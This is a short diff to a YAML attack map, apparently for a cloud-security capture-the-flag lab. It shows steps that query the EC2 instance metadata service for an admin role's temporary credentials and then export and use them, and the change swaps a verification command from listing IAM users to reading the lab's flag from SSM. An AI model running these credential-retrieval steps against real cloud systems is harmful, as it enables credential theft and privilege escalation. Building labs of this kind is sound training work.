@@ -84,7 +84,7 @@ attackMap:
         - description: "Retrieve the temporary credentials for the admin role"
           command: "curl -H \"X-aws-ec2-metadata-token: $TOKEN\" http://169.254.169.254/latest/meta-data/iam/security-credentials/$ROLE_NAME 2>/dev/null"
         - description: "Export the extracted credentials locally and verify admin access"
-          command: "export AWS_ACCESS_KEY_ID=<AccessKeyId> AWS_SECRET_ACCESS_KEY=<SecretAccessKey> AWS_SESSION_TOKEN=<Token> && aws iam list-users --max-items 3"
+          command: "export AWS_ACCESS_KEY_ID=<AccessKeyId> AWS_SECRET_ACCESS_KEY=<SecretAccessKey> AWS_SESSION_TOKEN=<Token> && aws ssm get-parameter --name /pathfinding-labs/flags/ssm-001-to-admin --query 'Parameter.Value' --output text"
 
     - from: target-role
       to: ctf-flag
